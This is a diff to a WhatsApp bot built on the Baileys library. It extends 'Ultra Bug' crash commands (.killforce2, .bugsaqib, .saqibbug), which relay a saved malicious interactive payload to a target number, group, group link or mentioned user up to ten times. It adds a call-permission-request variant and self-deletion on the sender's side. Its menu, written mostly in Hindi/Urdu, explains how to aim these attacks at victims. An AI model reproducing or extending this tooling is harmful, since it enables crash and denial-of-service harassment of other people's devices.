@@ -9,7 +9,8 @@
  */
 
 const path = require('path');
-const { jidNormalizedUser, generateWAMessageFromContent } = require('@whiskeysockets/baileys');
+const crypto = require('crypto');
+const { jidNormalizedUser, generateWAMessageFromContent, proto } = require('@whiskeysockets/baileys');
 const { blank, IosCrashParsing, iosinVisFC3, crashgrup } = require('../lib/famofc');
 const ownerManager = require('../utils/ownerManager');
 const settings = require('../settings');
@@ -53,6 +54,54 @@ const NATIVE_FLOW_ADDITIONAL_NODES = [
         ]
     }
 ];
+const CALL_PERMISSION_ADDITIONAL_NODES = [
+    {
+        tag: 'biz',
+        attrs: {},
+        content: [
+            {
+                tag: 'interactive',
+                attrs: { type: 'native_flow', v: '1' },
+                content: [{ tag: 'native_flow', attrs: { v: '2', name: 'call_permission_request' } }]
+            }
+        ]
+    }
+];
+
+async function resolveTargetJid(jid, sock, msg) {
+    if (!jid) return jid;
+    if (!String(jid).endsWith('@lid')) {
+        try {
+            return jidNormalizedUser(jid);
+        } catch (_) {
+            return jid;
+        }
+    }
+
+    try {
+        if (msg?.key?.remoteJid === jid && msg?.key?.remoteJidAlt && String(msg.key.remoteJidAlt).endsWith('@s.whatsapp.net')) {
+            return jidNormalizedUser(msg.key.remoteJidAlt);
+        }
+        if (msg?.key?.participant === jid && msg?.key?.participantAlt && String(msg.key.participantAlt).endsWith('@s.whatsapp.net')) {
+            return jidNormalizedUser(msg.key.participantAlt);
+        }
+
+        const lidDigits = String(jid).split('@')[0].split(':')[0].replace(/[^0-9]/g, '');
+        const linked = ownerManager.getLinkedPhoneForLid?.(lidDigits, sock);
+        if (linked) {
+            const pnDigits = normalizeTargetNumber(linked);
+            if (pnDigits.length >= 8) return `${pnDigits}@s.whatsapp.net`;
+        }
+
+        const mappedPn = await sock?.signalRepository?.lidMapping?.getPNForLID?.(jid);
+        if (mappedPn) {
+            const pnDigits = normalizeTargetNumber(String(mappedPn).split('@')[0].split(':')[0]);
+            if (pnDigits.length >= 8) return `${pnDigits}@s.whatsapp.net`;
+        }
+    } catch (_) {}
+
+    return jid;
+}
 
 function toSansBold(str) {
     return String(str || '').replace(/[A-Za-z0-9]/g, c => {
@@ -387,38 +436,86 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
     if (resolved.error) {
         return await sock.sendMessage(from, { text: resolved.error }, { quoted: msg });
     }
-    const { targetJid, count, mentionedJids } = resolved;
+    const { targetJid: rawTargetJid, count, mentionedJids } = resolved;
+    const targetJid = await resolveTargetJid(rawTargetJid, sock, msg);
 
-    if (await blockIfProtectedOwner(sock, from, msg, [targetJid, ...mentionedJids])) return;
+    if (await blockIfProtectedOwner(sock, from, msg, [rawTargetJid, targetJid, ...mentionedJids])) return;
 
-    const additionalNodes = Array.isArray(payloadData.additionalNodes) && payloadData.additionalNodes.length > 0
-        ? payloadData.additionalNodes
-        : NATIVE_FLOW_ADDITIONAL_NODES;
+    const buttonsList = interactiveMessage?.nativeFlowMessage?.buttons;
+    const isCallPermission = Array.isArray(buttonsList) && buttonsList.some(b => b?.name === 'call_permission_request');
+
+    const additionalNodes = isCallPermission
+        ? CALL_PERMISSION_ADDITIONAL_NODES
+        : (Array.isArray(payloadData.additionalNodes) && payloadData.additionalNodes.length > 0
+            ? payloadData.additionalNodes
+            : NATIVE_FLOW_ADDITIONAL_NODES);
+
+    let normalizedUserJid;
+    try {
+        const rawOwnJid = String(targetJid).endsWith('@lid') && sock.user?.lid ? sock.user.lid : sock.user?.id;
+        normalizedUserJid = rawOwnJid ? jidNormalizedUser(rawOwnJid) : undefined;
+    } catch (_) {
+        normalizedUserJid = sock.user?.id || undefined;
+    }
+
+    let preparedCallPermInteractive = null;
+    if (isCallPermission) {
+        const IM = proto.Message.InteractiveMessage;
+        preparedCallPermInteractive = IM.create({
+            header: IM.Header.create({ hasMediaAttachment: false }),
+            body: IM.Body.create({ text: interactiveMessage?.body?.text || 'mr saqibxsalu' }),
+            nativeFlowMessage: IM.NativeFlowMessage.create({
+                messageParamsJson: interactiveMessage?.nativeFlowMessage?.messageParamsJson || '{}',
+                buttons: buttonsList,
+                messageVersion: interactiveMessage?.nativeFlowMessage?.messageVersion || 1
+            })
+        });
+    }
 
     await sock.sendMessage(from, { react: { text: reactEmoji, key: msg.key } }).catch(() => {});
 
     try {
         for (let i = 0; i < count; i++) {
-            const msgToRelay = {
-                viewOnceMessage: {
-                    message: {
-                        messageContextInfo: {
-                            deviceListMetadata: {},
-                            deviceListMetadataVersion: 2
-                        },
-                        interactiveMessage
-                    }
+            const msgToRelay = isCallPermission
+                ? {
+                    messageContextInfo: {
+                        deviceListMetadata: {},
+                        deviceListMetadataVersion: 2,
+                        messageSecret: crypto.randomBytes(32)
+                    },
+                    interactiveMessage: preparedCallPermInteractive
                 }
-            };
+                : {
+                    viewOnceMessage: {
+                        message: {
+                            messageContextInfo: {
+                                deviceListMetadata: {},
+                                deviceListMetadataVersion: 2
+                            },
+                            interactiveMessage
+                        }
+                    }
+                };
 
             const richMessage = generateWAMessageFromContent(targetJid, msgToRelay, {
-                userJid: sock.user?.id || undefined,
-                ...(targetJid === from && msg?.message ? { quoted: msg } : {})
+                userJid: normalizedUserJid,
+                ...(!isCallPermission && targetJid === from && msg?.message ? { quoted: msg } : {})
             });
+
+            if (isCallPermission && richMessage?.key?.id && richMessage.message && globalThis.messageLogs && typeof globalThis.messageLogs === 'object') {
+                globalThis.messageLogs[richMessage.key.id] = {
+                    rawMessage: richMessage.message,
+                    text: '',
+                    remoteJid: targetJid,
+                    fromMe: true,
+                    timestamp: Date.now()
+                };
+            }
 
             await sock.relayMessage(targetJid, richMessage.message, {
                 messageId: richMessage.key.id,
-                additionalNodes
+                additionalNodes,
+                ...(isCallPermission ? { useCachedGroupMetadata: true } : {})
             });
 
             // Auto Delete-For-Me on sender/owner device so owner's WhatsApp stays clean & unaffected
@@ -467,9 +564,9 @@ async function killforce2Command(sock, from, msg, isOwner, args = []) {
     return await relaySavedInteractivePayload(sock, from, msg, isOwner, args, {
         payloadPath: KILLFORCE2_PAYLOAD_PATH,
         label: 'Ultra Bug',
-        bannerTitle: 'ULTRA BUG (.KILLFORCE2 / .BUGSAQIB)',
-        cmdExample: '.killforce2',
-        accessNote: 'Public (Default) — .killforce2owner / .bugsaqibowner se lock karein',
+        bannerTitle: 'ULTRA BUG (.KILLFORCE2 / .SAQIBBUG)',
+        cmdExample: '.saqibbug',
+        accessNote: 'Public (Default) — .saqibbugowner / .killforce2owner se lock karein',
         reactEmoji: '⚡'
     });
 }
@@ -544,12 +641,12 @@ async function bugmodeCommand(sock, from, msg, isOwner, args = [], botData = nul
 async function killforce2modeCommand(sock, from, msg, isOwner, args = [], botData = null, saveBotData = null, forcedMode = null) {
     return await toggleAccessModeCommand(sock, from, msg, isOwner, args, botData, saveBotData, forcedMode, {
         dataKey: 'killforce2Public',
-        cmdName: '.killforce2 / .bugsaqib',
+        cmdName: '.killforce2 / .bugsaqib / .saqibbug',
         modeCmd: '.killforce2mode',
         publicCmd: '.killforce2public',
         ownerCmd: '.killforce2owner',
-        bannerTitle: 'KILLFORCE2 / BUGSAQIB ACCESS',
-        modeLabel: 'KillForce2 / BugSaqib Mode'
+        bannerTitle: 'ULTRA BUG ACCESS MODE',
+        modeLabel: 'Ultra Bug Mode'
     });
 }
 
@@ -561,7 +658,7 @@ async function bugmenuCommand(sock, from, msg, botData = null) {
 `╭━━━〔 🛡️ ${toSansBold('MINI & ULTRA BUG MENU')} 🛡️ 〕━━━┈⊷
 ┃ 📊 *Live Access Status:*
 ┃ • 🐞 *MINI BUG* (*.bug* / *.safebug* / *.bugmini*) : ${bugStatus}
-┃ • ⚡ *ULTRA BUG* (*.killforce2* / *.bugsaqib*) : ${kf2Status}
+┃ • ⚡ *ULTRA BUG* (*.killforce2* / *.bugsaqib* / *.saqibbug*) : ${kf2Status}
 ┃ • *Rounds Limit:* Default 5x (1-10 max) + Auto Self-Clean
 ╰━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━┈⊷
 
@@ -579,38 +676,38 @@ async function bugmenuCommand(sock, from, msg, botData = null) {
 ┃    • *.bug 1203634xxxxx@g.us 5*
 ╰━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━┈⊷
 
-╭━━━〔 ⚡ *2. ULTRA BUG (.KILLFORCE2 / .BUGSAQIB) IN INBOX (DM)* 〕━━━┈⊷
-┃ _(High / Ultra level — *.killforce2* aur *.bugsaqib* dono same kaam karte hain)_
+╭━━━〔 ⚡ *2. ULTRA BUG (.KILLFORCE2 / .SAQIBBUG) IN INBOX (DM)* 〕━━━┈⊷
+┃ _(High / Ultra level — *.killforce2*, *.bugsaqib* aur *.saqibbug* sab same kaam karte hain)_
 ┃ 1️⃣ *Direct Inbox ke andar:*
-┃    • *.killforce2* / *.bugsaqib* (5x)  ya  *.bugsaqib 3*
+┃    • *.killforce2* / *.saqibbug* (5x)  ya  *.saqibbug 3*
 ┃ 2️⃣ *Number se (Pipe syntax):*
-┃    • *.killforce2 923001234567|5*
-┃    • *.bugsaqib 03001234567|3*
+┃    • *.saqibbug 923001234567|5*
+┃    • *.killforce2 03001234567|3*
 ┃ 3️⃣ *Number se (Space syntax):*
-┃    • *.killforce2 923001234567* (5x)
+┃    • *.saqibbug 923001234567* (5x)
 ┃    • *.bugsaqib 923001234567 4* (4x)
 ┃ 4️⃣ *Group mein Tag (@mention) karke:*
-┃    • *.killforce2 @user*  ya  *.bugsaqib @user 3*
+┃    • *.saqibbug @user*  ya  *.killforce2 @user 3*
 ┃ 5️⃣ *Kisi ke Message par Reply karke:*
-┃    • Reply + *.killforce2 inbox*  ya  *.bugsaqib inbox 3*
+┃    • Reply + *.saqibbug inbox*  ya  *.killforce2 inbox 3*
 ┃    _(Note: *dm 3* bhi kaam karta hai)_
 ╰━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━┈⊷
 
-╭━━━〔 ⚡ *3. ULTRA BUG (.KILLFORCE2 / .BUGSAQIB) IN GROUP (GC)* 〕━━━┈⊷
+╭━━━〔 ⚡ *3. ULTRA BUG (.KILLFORCE2 / .SAQIBBUG) IN GROUP (GC)* 〕━━━┈⊷
 ┃ 1️⃣ *Group ke andar (Default 5x):*
-┃    • *.killforce2*  ya  *.bugsaqib*
+┃    • *.killforce2*  ya  *.saqibbug*
 ┃ 2️⃣ *Custom Count (1-10):*
-┃    • *.bugsaqib 3*  ya  *.killforce2 gc 5*
+┃    • *.saqibbug 3*  ya  *.killforce2 gc 5*
 ┃ 3️⃣ *Group Link se:*
-┃    • *.killforce2 https://chat.whatsapp.com/XXXX 5*
+┃    • *.saqibbug https://chat.whatsapp.com/XXXX 5*
 ┃ 4️⃣ *Group JID se:*
-┃    • *.bugsaqib 1203634xxxxx@g.us 5*
+┃    • *.killforce2 1203634xxxxx@g.us 5*
 ╰━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━┈⊷
 
 ╭━━━〔 🔐 *4. ACCESS MODE (OWNER ONLY)* 〕━━━┈⊷
 ┃ • *.bugpublic* / *.bugowner* / *.bugmode*
 ┃ • *.killforce2public* / *.killforce2owner* / *.killforce2mode*
-┃ • *.bugsaqibpublic* / *.bugsaqibowner* / *.bugsaqibmode*
+┃ • *.saqibbugpublic* / *.saqibbugowner* / *.saqibbugmode*
 ╰━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━┈⊷
 ⚡ *Powered by MR SAQIB MD*`;
 
